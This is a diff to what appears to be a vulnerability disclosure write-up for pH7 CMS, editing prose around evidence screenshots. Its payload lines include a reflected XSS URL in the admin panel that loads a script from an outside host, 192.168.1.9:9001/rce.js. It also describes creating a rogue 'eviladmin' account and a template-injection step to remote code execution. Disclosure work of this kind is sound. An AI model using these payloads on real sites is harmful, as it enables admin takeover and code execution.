@@ -90,7 +90,11 @@ http://localhost/ph7/admin123/admin/browse?x="><script src="http://192.168.1.9:9
 
 ![Image 4](evidence/image4.png)
 
+Proof that eviladmin was created:
+
 ![Image 5](evidence/image5.png)
+
+Then we can login as eviladmin:
 
 ![Image 6](evidence/image6.png)
 
@@ -104,7 +108,7 @@ http://localhost/ph7/admin123/admin/browse?x="><script src="http://192.168.1.9:9
 http://localhost/ph7/admin123/file/publicEdit?file=templates/themes/base/tpl/layout.tpl
 ```
 
-So: load …/file/publicEdit?file=templates/themes/base/tpl/layout.tpl, drop the payload in the beginning and save:
+Load …/file/publicEdit?file=templates/themes/base/tpl/layout.tpl, drop the payload in the beginning and save:
 ```
 {{ echo 'RCE-PROOF-' . (7*7) }}
 ```
@@ -137,7 +141,7 @@ http://localhost/ph7/
 
 ### Automation:
 
-
+Run the script:
 
 ```
 http://localhost/ph7/admin123/user/browse?x=%22%3E%3Cscript%20src=%22http://192.168.1.9:9001/rce.js%22%3E
